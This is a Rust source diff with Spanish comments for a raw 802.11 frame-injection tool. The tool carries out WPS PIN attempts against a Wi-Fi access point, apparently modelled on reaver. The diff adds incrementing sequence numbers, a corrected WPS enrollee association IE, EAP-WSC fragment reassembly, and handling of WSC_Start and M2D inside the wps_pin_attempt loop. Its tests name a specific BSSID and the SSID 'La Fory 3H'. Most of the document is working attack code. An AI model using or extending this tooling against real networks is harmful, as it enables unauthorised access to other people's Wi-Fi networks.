@@ -244,6 +244,19 @@ fn build_aic_data_packet(frame: &[u8], vif_idx: u8, staid: u8, status_desc_addr:
     out
 }
 
+static TX_SEQ: AtomicU16 = AtomicU16::new(0);
+
+/// Sequence Control (fragment 0) con Sequence Number creciente por trama.
+/// El firmware no reescribe la secuencia en TX crudo: si todos los
+/// EAPOL/mgmt salen con seq=0, el AP los descarta como duplicados.
+fn seq_ctl_for(seq: u16) -> [u8; 2] {
+    ((seq & 0x0FFF) << 4).to_le_bytes()
+}
+
+fn next_tx_seq_ctl() -> [u8; 2] {
+    seq_ctl_for(TX_SEQ.fetch_add(1, Ordering::Relaxed))
+}
+
 fn build_aic_mgmt_frame(fc: u16, da: [u8; 6], sa: [u8; 6], bssid: [u8; 6],
                         body: &[u8]) -> Vec<u8> {
     let mut f = Vec::with_capacity(24 + body.len());
@@ -252,7 +265,7 @@ fn build_aic_mgmt_frame(fc: u16, da: [u8; 6], sa: [u8; 6], bssid: [u8; 6],
     f.extend_from_slice(&da);
     f.extend_from_slice(&sa);
     f.extend_from_slice(&bssid);
-    f.extend_from_slice(&0u16.to_le_bytes()); // seq ctl
+    f.extend_from_slice(&next_tx_seq_ctl()); // seq ctl
     f.extend_from_slice(body);
     f
 }
@@ -281,8 +294,33 @@ fn build_aic_assoc_req(bssid: [u8; 6], sta: [u8; 6], ssid: &[u8], rsn: Option<&[
     build_aic_mgmt_frame(0x0000, bssid, sta, bssid, &body)
 }
 
-/// AssocReq RSN + WPS IE completo (cont.195: el IE mínimo con 0x104A/0x1044
-/// no lo acepta el AP; se usa el IE con UUID-E/AuthType/Model/ConfigMethods).
+/// IE WPS de (Re)Association Request de un enrollee estandar (hostap
+/// `wps_build_assoc_req_ie(WPS_REQ_ENROLLEE)`): IE completo `DD len 00 50 F2 04`
+/// + Version(0x104A)=1.0 + Request Type(0x103A)=Enrollee(1) + WFA VendorExt
+/// (0x1049, Version2=2.0). El IE que anuncia el AP en su beacon NO sirve aqui
+/// (es el del registrador).
+fn build_wps_assoc_req_ie_enrollee() -> Vec<u8> {
+    let mut attrs = Vec::with_capacity(20);
+    attrs.extend_from_slice(&wps_attr(0x104A, &[0x10]));
+    attrs.extend_from_slice(&wps_attr(0x103A, &[0x01]));
+    attrs.extend_from_slice(&wps_attr(0x1049, &[0x00, 0x37, 0x2A, 0x00, 0x01, 0x20]));
+    let mut ie = Vec::with_capacity(6 + attrs.len());
+    ie.push(221);
+    ie.push((4 + attrs.len()) as u8);
+    ie.extend_from_slice(&[0x00, 0x50, 0xF2, 0x04]);
+    ie.extend_from_slice(&attrs);
+    ie
+}
+
+/// Acepta un IE completo (`DD len 00 50 F2 04 ...`) o solo su payload y
+/// devuelve el payload sin cabeceras IE (evita el doble `DD len` historico).
+fn wps_ie_payload(mut ie: &[u8]) -> &[u8] {
+    while ie.len() >= 2 && ie[0] == 221 && ie[1] as usize == ie.len() - 2 {
+        ie = &ie[2..];
+    }
+    ie
+}
+
 fn build_aic_assoc_req_wps_ie(bssid: [u8; 6], sta: [u8; 6], ssid: &[u8], rsn: Option<&[u8]>,
                               wps_ie: &[u8]) -> Vec<u8> {
     let mut body = Vec::with_capacity(96 + ssid.len());
@@ -297,9 +335,11 @@ fn build_aic_assoc_req_wps_ie(bssid: [u8; 6], sta: [u8; 6], ssid: &[u8], rsn: Op
     let generic: [u8; 20] = [0x01,0x00, 0x00,0x0f,0xac,0x04, 0x01,0x00, 0x00,0x0f,0xac,0x04,
                              0x01,0x00, 0x00,0x0f,0xac,0x02, 0x00,0x00];
     let rsn_ie = rsn.unwrap_or(&generic);
-    body.push(48); body.push(rsn_ie.len().min(255) as u8); body.extend_from_slice(rsn_ie);
-    body.push(221); body.push(wps_ie.len().min(255) as u8);
-    body.extend_from_slice(&wps_ie[..wps_ie.len().min(255)]);
+    body.push(48); body.push(rsn_ie.len().min(255) as u8); body.extend_from_slice(&rsn_ie);
+    let payload = wps_ie_payload(wps_ie);
+    let n = payload.len().min(255);
+    body.push(221); body.push(n as u8);
+    body.extend_from_slice(&payload[..n]);
     build_aic_mgmt_frame(0x0000, bssid, sta, bssid, &body)
 }
 
@@ -313,7 +353,7 @@ fn build_aic_eapol_start(bssid: [u8; 6], sta: [u8; 6]) -> Vec<u8> {
     f.extend_from_slice(&bssid);                   // addr1 (RA/DA)
     f.extend_from_slice(&sta);                     // addr2 (TA/SA)
     f.extend_from_slice(&bssid);                   // addr3 (DA)
-    f.extend_from_slice(&0u16.to_le_bytes());      // seq ctl
+    f.extend_from_slice(&next_tx_seq_ctl());       // seq ctl
     f.extend_from_slice(&[0xaa, 0xaa, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8e]); // LLC/SNAP EAPOL
     f.extend_from_slice(&[0x02, 0x01, 0x00, 0x00]); // ver 2, type 1 (Start), len 0
     f
@@ -327,28 +367,9 @@ fn build_aic_eapol_start(bssid: [u8; 6], sta: [u8; 6]) -> Vec<u8> {
 
 // Protocolo WPS (DH/KDF/TLV/M1) movido a wps_proto.rs (E0-46 F1); la sonda usa EnrolleeSession.
 
-/// Assoc request como la clientless + IE WPS (221/0050F2/01: Version+WPSState).
-#[allow(dead_code)] // variante mínima 0x104A/0x1044; cont.195 no la acepta el AP
+/// Assoc request con IE WPS de enrollee (mismo camino que el probe).
 fn build_aic_assoc_req_wps(bssid: [u8; 6], sta: [u8; 6], ssid: &[u8], rsn: Option<&[u8]>) -> Vec<u8> {
-    let mut body = Vec::with_capacity(96 + ssid.len());
-    body.extend_from_slice(&0x0431u16.to_le_bytes());
-    body.extend_from_slice(&10u16.to_le_bytes());
-    body.push(0); body.push(ssid.len().min(32) as u8);
-    body.extend_from_slice(&ssid[..ssid.len().min(32)]);
-    let rates = [0x82u8, 0x84, 0x8b, 0x96, 0x0c, 0x12, 0x18, 0x24];
-    body.push(1); body.push(rates.len() as u8); body.extend_from_slice(&rates);
-    let erates = [0x30u8, 0x48, 0x60, 0x6c];
-    body.push(50); body.push(erates.len() as u8); body.extend_from_slice(&erates);
-    let generic: [u8; 20] = [0x01,0x00, 0x00,0x0f,0xac,0x04, 0x01,0x00, 0x00,0x0f,0xac,0x04,
-                             0x01,0x00, 0x00,0x0f,0xac,0x02, 0x00,0x00];
-    let rsn_ie = rsn.unwrap_or(&generic);
-    body.push(48); body.push(rsn_ie.len().min(255) as u8); body.extend_from_slice(rsn_ie);
-    // Sin HT IE: cont.182/194 con HT + WPS caen assoc sin respuesta (status None).
-    let mut wps_ie = vec![0x00, 0x50, 0xF2, 0x01];
-    wps_ie.extend_from_slice(&wps_attr(0x104A, &0x0010u16.to_be_bytes()));
-    wps_ie.extend_from_slice(&wps_attr(0x1044, &[1]));
-    body.push(221); body.push(wps_ie.len().min(255) as u8); body.extend_from_slice(&wps_ie);
-    build_aic_mgmt_frame(0x0000, bssid, sta, bssid, &body)
+    build_aic_assoc_req_wps_ie(bssid, sta, ssid, rsn, &build_wps_assoc_req_ie_enrollee())
 }
 
 /// Trama 802.11 data ToDS + SNAP + 802.1X alrededor de un cuerpo EAP.
@@ -359,7 +380,7 @@ fn build_aic_eap_frame(bssid: [u8; 6], sta: [u8; 6], eap: &[u8]) -> Vec<u8> {
     f.extend_from_slice(&bssid);
     f.extend_from_slice(&sta);
     f.extend_from_slice(&bssid);
-    f.extend_from_slice(&0u16.to_le_bytes());
+    f.extend_from_slice(&next_tx_seq_ctl());
     f.extend_from_slice(&[0xaa, 0xaa, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8e]);
     f.extend_from_slice(&[0x02, 0x00]); // 802.1X ver2, tipo packet
     f.extend_from_slice(&(eap.len() as u16).to_be_bytes());
@@ -1601,12 +1622,16 @@ fn wps_pin_attempt(
     let mut last_m1_resend = Instant::now();
     let mut last_assoc_spam = Instant::now();
     let mut identity_eid: u8 = 0;
+    let mut start_eid: u8 = 0;
+    let mut start_received = false;
     let mut m1_id_used: u8 = 0;
     let mut m1_bytes: Vec<u8> = Vec::new();
     let mut m3_bytes: Vec<u8> = Vec::new();
     let mut m5_bytes: Vec<u8> = Vec::new();
     let mut m7_bytes: Vec<u8> = Vec::new();
     let mut eap_counter: u8 = 1;
+    // Reensamblado de fragmentos EAP-WSC del AP (flags MF/LF).
+    let mut frag: Option<(u8, Vec<u8>)> = None;
     // Sesión enrollee nueva por PIN (nonce/UUID nuevos; privk DH reutilizada).
     let mut nonce_e = [0u8; 16];
     rng.fill_bytes(&mut nonce_e);
@@ -1625,14 +1650,17 @@ fn wps_pin_attempt(
             rep.cancelled = true;
             break;
         }
-        if !rep.m1 && (rep.identity || (!link.stale && estart_at.elapsed() > Duration::from_secs(4))) {
+        // M1 solo tras EAP-Request Expanded WSC_Start (hostap: WAIT_START).
+        // En modo stale (sin Start) se mantiene el fallback diagnostico a 4 s.
+        if !rep.m1 && (start_received || (link.stale && estart_at.elapsed() > Duration::from_secs(4))) {
             let m1 = wps_session.build_m1();
             m1_bytes = m1.clone();
-            m1_id_used = if rep.identity { identity_eid } else { eap_counter };
+            m1_id_used = if start_received { start_eid } else if rep.identity { identity_eid } else { eap_counter };
             let eap = build_eap_wfa(2, m1_id_used, 0x04, &m1);
             eap_counter = eap_counter.wrapping_add(1);
             let frame = build_aic_eap_frame(bssid, sta, &eap);
-            println!("AIC_WPS_PROBE m1_tx={}", send11w(&frame));
+            println!("AIC_WPS_PROBE m1_tx={} (id={} start={} identity={})",
+                send11w(&frame), m1_id_used, start_received, rep.identity);
             rep.m1 = true;
             println!("AIC_WPS_PROBE m1_sent len={}", m1.len());
         }
@@ -1715,15 +1743,13 @@ fn wps_pin_attempt(
             if code == 1 && etype == 1 {
                 rep.identity = true;
                 identity_eid = eid;
-                m1_id_used = eid;
-                let mut eap = vec![2u8, eid, 0, 0, 1];
-                eap.extend_from_slice(&sta);
-                let l = (eap.len() as u16).to_be_bytes();
-                eap[2] = l[0];
-                eap[3] = l[1];
+                // hostap EAP-WSC: la identidad del enrollee es el literal
+                // WFA-SimpleConfig-Enrollee-1-0 (no la MAC); el servidor elige
+                // rol enrollee por este string.
+                let eap = build_eap_identity_response(eid, WSC_ID_ENROLLEE);
                 let frame = build_aic_eap_frame(bssid, sta, &eap);
-                let _ = send11(&frame);
-                println!("AIC_WPS_PROBE identity_resp enviada");
+                let tx_id = send11w(&frame);
+                println!("AIC_WPS_PROBE identity_resp enviada ({tx_id})");
                 if link.stale {
                     std::thread::spawn(|| unsafe {
                         use windows::core::PCWSTR;
@@ -1746,7 +1772,8 @@ fn wps_pin_attempt(
             if code != 1 || etype != 0xFE {
                 continue;
             }
-            if f.len() < boff + 8 || boff < 5 {
+            // EAP-Expanded: type(1)+vendor(3)+vtype(4)+opcode(1)+flags(1)+payload.
+            if f.len() < boff + 9 || boff < 5 {
                 continue;
             }
             if f[boff..boff + 3] != [0x00, 0x37, 0x2A] {
@@ -1757,15 +1784,73 @@ fn wps_pin_attempt(
                 continue;
             }
             let opcode = f[boff + 7];
+            let eflags = f[boff + 8];
             let eap_len = u16::from_be_bytes([f[boff - 3], f[boff - 2]]) as usize;
             let body_end = (boff - 5 + eap_len).min(f.len());
-            if body_end < boff + 8 {
+            if body_end < boff + 9 {
                 continue;
             }
-            let payload = &f[boff + 8..body_end];
+            let mut chunk_start = boff + 9;
+            let mut total_len: Option<usize> = None;
+            if eflags & 0x02 != 0 {
+                if chunk_start + 2 > body_end { continue; }
+                total_len = Some(u16::from_be_bytes([f[chunk_start], f[chunk_start + 1]]) as usize);
+                chunk_start += 2;
+            }
+            let chunk = &f[chunk_start..body_end];
+            let complete: Option<(u8, Vec<u8>)> = if eflags & 0x01 != 0 {
+                match frag.as_mut() {
+                    Some((fo, fb)) if *fo == opcode => fb.extend_from_slice(chunk),
+                    Some(_) => {
+                        println!("AIC_WPS_PROBE_FRAG opcode cambia a 0x{opcode:02x}");
+                        frag = Some((opcode, chunk.to_vec()));
+                    }
+                    None => frag = Some((opcode, chunk.to_vec())),
+                }
+                println!("AIC_WPS_PROBE_FRAG opcode=0x{opcode:02x} flags=0x{eflags:02x} chunk={} total={:?}",
+                    chunk.len(), total_len);
+                None
+            } else if let Some((fo, mut fb)) = frag.take() {
+                if fo != opcode {
+                    println!("AIC_WPS_PROBE_FRAG opcode final=0x{opcode:02x} esperado=0x{fo:02x}");
+                }
+                fb.extend_from_slice(chunk);
+                Some((opcode, fb))
+            } else {
+                Some((opcode, chunk.to_vec()))
+            };
+            let Some((opcode, payload_v)) = complete else { continue; };
+            let payload = payload_v.as_slice();
+            if opcode == 0x01 {
+                // WSC_Start (sin payload): el registrador pide iniciar WSC.
+                start_received = true;
+                start_eid = eid;
+                println!("AIC_WPS_PROBE wsc_start eid={eid} flags=0x{eflags:02x}");
+                if rep.m1 && !m1_bytes.is_empty() && last_m1_resend.elapsed() >= Duration::from_secs(1) {
+                    last_m1_resend = Instant::now();
+                    let eap = build_eap_wfa(2, eid, 0x04, &m1_bytes);
+                    let frame = build_aic_eap_frame(bssid, sta, &eap);
+                    println!("AIC_WPS_PROBE m1_resend(start) tx={}", send11w(&frame));
+                }
+                continue;
+            }
+            if opcode == 0x02 || opcode == 0x05 {
+                println!("AIC_WPS_PROBE wsc opcode=0x{opcode:02x} flags=0x{eflags:02x} len={}", payload.len());
+                if opcode == 0x02 { rep.eap_success = true; }
+                continue;
+            }
+            if opcode != 0x03 && opcode != 0x04 {
+                println!("AIC_WPS_PROBE wsc opcode=0x{opcode:02x} ignorado flags=0x{eflags:02x} len={}", payload.len());
+                continue;
+            }
             let tlvs = wps_parse_tlvs(payload);
-            for (tag, val) in tlvs.iter().take(16) {
-                println!("  [wps] opcode=0x{opcode:02x} attr=0x{tag:04x} len={}", val.len());
+            let mtype_dbg = wps_attr_get(&tlvs, 0x1022).and_then(|v| v.first().copied()).unwrap_or(0);
+            for (tag, val) in tlvs.iter().take(18) {
+                let vpreview = match *tag {
+                    0x1022 | 0x104a | 0x1009 | 0x1012 | 0x1002 => format!(" val=0x{}", val.iter().map(|b| format!("{b:02x}")).collect::<String>()),
+                    _ => String::new(),
+                };
+                println!("  [wps] opcode=0x{opcode:02x} msg=0x{mtype_dbg:02x} attr=0x{tag:04x} len={}{}", val.len(), vpreview);
             }
             if opcode == 0x03 {
                 let c = wps_attr_get(&tlvs, 0x1009)
@@ -1790,6 +1875,16 @@ fn wps_pin_attempt(
                 break;
             }
             let mtype = wps_attr_get(&tlvs, 0x1022).and_then(|v| v.first().copied()).unwrap_or(0);
+            if mtype == MSG_M2D {
+                let c = wps_attr_get(&tlvs, 0x1009)
+                    .filter(|e| e.len() >= 2)
+                    .map(|e| u16::from_be_bytes([e[0], e[1]]));
+                rep.cfg_error = c;
+                println!("AIC_WPS_PROBE m2d cfg_error={:?} (registrador no listo / credencial no disponible)", c);
+                rep.inconclusive = Some(format!("M2D config_error={:?}", c));
+                // M2D no prueba el PIN: se reporta inconcluso y se para este intento.
+                break;
+            }
             if mtype == MSG_M2 {
                 rep.m2 = true;
                 let m2_payload = payload.to_vec();
@@ -3036,43 +3131,23 @@ fn main() {
             ie_buf.push(48u8);
             ie_buf.push(rsn.len().min(255) as u8);
             ie_buf.extend_from_slice(&rsn[..rsn.len().min(255)]);
-            // WPS IE (0xDD, vendor Microsoft 0x0050F204) - atributos mínimos para WPS enrollee
-            let wps_ie: Vec<u8> = {
-                let mut v = Vec::new();
-                v.push(0xDD); // Vendor Specific
-                let mut attrs = Vec::new();
-                // 0x104A (AP Setup Locked) se omite: con 0x10/0x104A el AP
-                // descarta el AssocReq (cont.195/196/197). Selected Registrar=0.
-                attrs.extend_from_slice(&wps_attr(0x1041, &[0x00]));
-                attrs.extend_from_slice(&wps_attr(0x1008, &0x0104u16.to_be_bytes()));
-                let mut uuid_e = [0u8; 16];
-                uuid_e[0..6].copy_from_slice(&sta);
-                attrs.extend_from_slice(&wps_attr(0x1047, &uuid_e));
-                attrs.extend_from_slice(&wps_attr(0x1054, &[0x00,0x01,0x00,0x50,0xF2,0x00,0x01,0x00]));
-                attrs.extend_from_slice(&wps_attr(0x1011, b"UIFIPILL"));
-                attrs.extend_from_slice(&wps_attr(0x103C, &[0x03]));
-                let ie_len_total = (4 + attrs.len()).min(255) as u8;
-                v.push(ie_len_total);
-                v.extend_from_slice(&0x0050F204u32.to_be_bytes());
-                v.extend_from_slice(&attrs);
-                v
-            };
+            // WPS IE de (Re)Association Request: DD len 00 50 F2 04 + Version +
+            // Request Type (enrollee), como hostap/reaver. Antes se construia sin
+            // Version/Request Type y `build_aic_assoc_req_wps_ie` le anteponia
+            // otro DD len (IE malformado -> el AP lo ignoraba y no iniciaba WSC).
+            let wps_ie = build_wps_assoc_req_ie_enrollee();
             ie_buf.extend_from_slice(&wps_ie);
             let ie_len = ie_buf.len().min(256) as u16;
             ie_buf.truncate(256);
             ie_buf.resize(256, 0);
-            // El IE capturado del beacon (AIC_WPS_IE_FILE) sustituye al construido:
-            // el AP puede rechazar variantes propias (cont.195-199).
-            let wps_ie_use: Vec<u8> = if let Some(p) = std::env::var("AIC_WPS_IE_FILE").ok() {
-                std::fs::read(&p).unwrap_or_else(|_| wps_ie.clone())
-            } else if std::path::Path::new(r"C:\Users\Public\aic_wps_ie.bin").exists() {
-                std::fs::read(r"C:\Users\Public\aic_wps_ie.bin").unwrap_or_else(|_| wps_ie.clone())
-            } else if let Some(ref v) = wps_ie_cap {
-                v.clone()
-            } else {
-                wps_ie.clone()
+            // Override solo explicito para diagnostico (nunca el IE del beacon:
+            // ese es el del registrador y no el de un AssocReq de enrollee).
+            let wps_ie_use: Vec<u8> = match std::env::var("AIC_WPS_IE_FILE").ok() {
+                Some(p) if !p.is_empty() => std::fs::read(&p).unwrap_or_else(|_| wps_ie.clone()),
+                _ => wps_ie.clone(),
             };
-            println!("AIC_WPS_PROBE wps_ie_use={}B", wps_ie_use.len());
+            println!("AIC_WPS_PROBE wps_ie_use={}B hex={}", wps_ie_use.len(),
+                wps_ie_use.iter().map(|b| format!("{b:02x}")).collect::<String>());
 
             // D-04 cont.176-179: SM_CONNECT devuelve IND status=1 y no emite Auth en aire.
             // Camino probado (cont.176): vif monitor + TXU_CNTRL_MGMT + auth/assoc raw.
@@ -4631,6 +4706,8 @@ mod tests {
         rsn_caps, rsn_akms, eapol_key_kind, target_m1_m2_observed, peer_candidate, pick_targets,
         wps_pin_checksum, dh_pubkey, dh_shared, wps_attr, wps_parse_tlvs, wps_attr_get, wps_kdf,
         rx_frames, urb_packet_at, RX_HRL,
+        build_wps_assoc_req_ie_enrollee, build_aic_assoc_req_wps_ie, wps_ie_payload,
+        seq_ctl_for, build_aic_eap_frame, build_aic_eapol_start,
     };
 
     #[test]
@@ -5194,6 +5271,69 @@ mod tests {
         let k = wps_kdf(&[7u8; 32], b"Wi-Fi Easy and Secure Key Derivation", 80);
         assert_eq!(k.len(), 80);
         assert_eq!(k, wps_kdf(&[7u8; 32], b"Wi-Fi Easy and Secure Key Derivation", 80));
+    }
+
+    #[test]
+    fn wps_assoc_req_ie_is_single_wrapped_enrollee_ie() {
+        // hostap wps_build_assoc_req_ie(WPS_REQ_ENROLLEE): DD len 00 50 F2 04
+        // + Version(0x104A)=0x10 + Request Type(0x103A)=1 + WFA VendorExt
+        // (0x1049, Version2=2.0).
+        let ie = build_wps_assoc_req_ie_enrollee();
+        assert_eq!(ie, vec![
+            0xdd, 0x18, 0x00, 0x50, 0xf2, 0x04,
+            0x10, 0x4a, 0x00, 0x01, 0x10,
+            0x10, 0x3a, 0x00, 0x01, 0x01,
+            0x10, 0x49, 0x00, 0x06, 0x00, 0x37, 0x2a, 0x00, 0x01, 0x20,
+        ]);
+        assert_eq!(wps_ie_payload(&ie), &ie[2..]);
+        assert_eq!(wps_ie_payload(&ie[2..]), &ie[2..]);
+        // IE con doble cabecera historica: se pelan ambas.
+        let mut twice = vec![0xdd, ie.len() as u8];
+        twice.extend_from_slice(&ie);
+        assert_eq!(wps_ie_payload(&twice), &ie[2..]);
+    }
+
+    #[test]
+    fn assoc_req_contains_single_valid_wps_ie() {
+        let bssid = [0xd8, 0xa7, 0x56, 0x31, 0xbf, 0x13];
+        let sta = [0x00, 0x1d, 0x43, 0x10, 0x0e, 0x69];
+        let wps = build_wps_assoc_req_ie_enrollee();
+        let f_full = build_aic_assoc_req_wps_ie(bssid, sta, b"La Fory 3H", None, &wps);
+        let f_payload = build_aic_assoc_req_wps_ie(bssid, sta, b"La Fory 3H", None, &wps[2..]);
+        assert_eq!(&f_full[24..], &f_payload[24..]);
+        // Tras la cabecera mgmt (24 B): cap+listen (4 B) y luego IEs.
+        let mut i = 28usize;
+        let mut wps_ies = 0usize;
+        while i + 2 <= f_full.len() {
+            let eid = f_full[i];
+            let len = f_full[i + 1] as usize;
+            let end = i + 2 + len;
+            assert!(end <= f_full.len());
+            if eid == 221 {
+                wps_ies += 1;
+                assert_eq!(&f_full[i..end], &wps[..]);
+            }
+            i = end;
+        }
+        assert_eq!(wps_ies, 1);
+        assert_eq!(i, f_full.len());
+    }
+
+    #[test]
+    fn seq_ctl_increments_sequence_number_with_fragment_zero() {
+        assert_eq!(seq_ctl_for(0x0012), [0x20, 0x01]);
+        assert_eq!(seq_ctl_for(0x1000), [0, 0]);
+        assert_eq!(seq_ctl_for(0x0fff), [0xf0, 0xff]);
+        let sta = [0x00, 0x1d, 0x43, 0x10, 0x0e, 0x69];
+        let bssid = [0xd8, 0xa7, 0x56, 0x31, 0xbf, 0x13];
+        let f1 = build_aic_eap_frame(bssid, sta, &[2, 1, 0, 5, 1]);
+        let f2 = build_aic_eapol_start(bssid, sta);
+        for f in [&f1, &f2] {
+            assert_eq!(f[22] & 0x0f, 0); // fragmento 0
+        }
+        let s1 = u16::from_le_bytes([f1[22], f1[23]]) >> 4;
+        let s2 = u16::from_le_bytes([f2[22], f2[23]]) >> 4;
+        assert_ne!(s1, s2);
     }
 
     #[test]
